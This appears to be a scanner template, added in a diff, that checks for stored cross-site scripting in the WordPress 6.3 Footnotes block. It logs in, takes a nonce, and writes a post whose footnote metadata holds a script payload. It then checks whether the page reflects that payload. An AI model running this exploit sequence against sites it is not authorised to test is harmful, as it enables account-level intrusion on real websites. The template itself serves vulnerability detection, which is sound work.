@@ -1,0 +1,55 @@
+id: wp-footnote-xss
+info:
+  name: WordPress 6.3-6.3.1 Footnotes Block - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - xss
+  - wp
+  - wordpress
+  - footnote
+  - authenticated
+  - vuln
+requests:
+- raw:
+  - 'POST /wp-login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Cookie: wordpress_test_cookie=WP%20Cookie%20check
+
+
+    log={{username}}&pwd={{password}}&wp-submit=Log+In&testcookie=1
+
+    '
+  - 'GET /wp-admin/post-new.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - "POST /?rest_route=/wp/v2/posts/{{postid}} HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\nX-HTTP-Method-Override:\
+    \ PUT\nX-WP-Nonce: {{nonce}}\n\n{\n  \"id\": {{postid}},\n  \"title\": \"Stored XSS via Footnote Block\",\n  \"content\"\
+    : \"<!-- wp:paragraph -->\\n<p>Test CVE<sup data-fn=\\\"testid\\\" class=\\\"fn\\\"><a href=\\\"#testid\\\" id=\\\"testid-link\\\
+    \">1</a></sup></p>\\n<!-- /wp:paragraph -->\\n\\n<!-- wp:footnotes /-->\",\n  \"meta\": {\n    \"footnotes\": \"[{\\\"\
+    content\\\":\\\"<script>alert(document.domain)</script>\\\",\\\"id\\\":\\\"testid\\\"}]\"\n  },\n  \"status\": \"pending\"\
+    \n}\n"
+  - 'GET /?p={{postid}} HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code_4 == 200
+    - contains(body_4, "<script>alert(document.domain)</script>")
+    - contains(header_4, "text/html")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
